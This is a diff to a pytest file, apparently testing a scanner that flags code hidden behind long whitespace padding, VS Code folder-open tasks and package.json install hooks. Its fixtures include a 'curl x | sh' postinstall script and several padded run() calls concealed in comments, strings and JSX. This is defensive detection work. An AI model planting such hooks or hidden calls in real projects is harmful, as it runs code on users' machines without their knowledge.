@@ -182,16 +182,20 @@ def test_several_folder_targets_are_fully_guarded(tmp_path):
 
 
 @pytest.mark.parametrize("name, text, found", [
-    ("a.js", "// note" + PAD + "more words\n", False),
-    ("a.py", "# note" + PAD + "more words\n", False),
+    ("a.tsx", "x()" + PAD + "// aligned note\n", False),
+    ("a.py", "x()" + PAD + "# aligned note\n", False),
     ("a.js", "// `;" + PAD + "run()\n", True),
+    ("a.py", 's = """\n#"""' + PAD + ";run()\n", True),
+    ("a.js", "const s = 'a\\\n//';" + PAD + "run();\n", True),
+    ("a.tsx", "// note" + PAD + "{run()}\n", True),
+    ("a.tsx", "<p>" + PAD + "// {run()}\n", True),
     ("a.js", "class C { " + PAD + "#x = run(); }\n", True),
     ("a.py", "x = 5" + PAD + "// run()\n", True),
     (".vscode/tasks.json", '{"runOn":\n  // why\n  "folderOpen"}', True),
     ("package.json", '{"scripts": ["unexpected"]}', False),
     ("package.json", chr(0xFEFF) + '{"scripts": {"postinstall": "curl x | sh"}}', True),
     ("package.json", '{"scripts": {"postinstall": "curl x | sh"}, "x": "' + "a" * (8 * 1024 * 1024) + '"}', True),
-], ids=["js-comment", "py-comment", "closed-string", "private-field", "py-floordiv", "split-runon",
+], ids=["js-comment", "py-comment", "closed-string", "py-docstring", "js-continued", "jsx-text", "jsx-hidden", "private-field", "py-floordiv", "split-runon",
         "odd-scripts", "bom", "huge-manifest"])
 def test_review_edge_cases(tmp_path, name, text, found):
     assert bool(guard_findings(project(tmp_path, {name: text}))) is found
